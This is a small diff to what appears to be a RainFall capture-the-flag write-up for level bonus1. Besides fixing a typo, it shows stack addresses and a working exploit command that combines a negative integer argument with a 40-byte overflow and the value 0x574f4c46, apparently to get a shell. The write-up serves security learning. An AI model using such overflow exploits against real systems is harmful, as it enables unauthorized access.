@@ -77,7 +77,9 @@ ESP     = 0xbffff6b0
 integer = 0xbffff6ec $esp+0x3c
 dst[40] = 0xbffff6c4 $esp+0x14
 ```
-In order to overwite integer value, `av[2]` must have 40 bytes followed by value `0x574f4c46`.
+In order to overwrite integer value, `av[2]` must have 40 bytes followed by value `0x574f4c46`.
+
+Exploit and log on to the next level.
 ```shell
 bonus1@RainFall:~$ /home/user/bonus1/bonus1 -2147483600 $(python -c "import struct; print('Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2A' + struct.pack('I', 0x574f4c46))")
 $ id
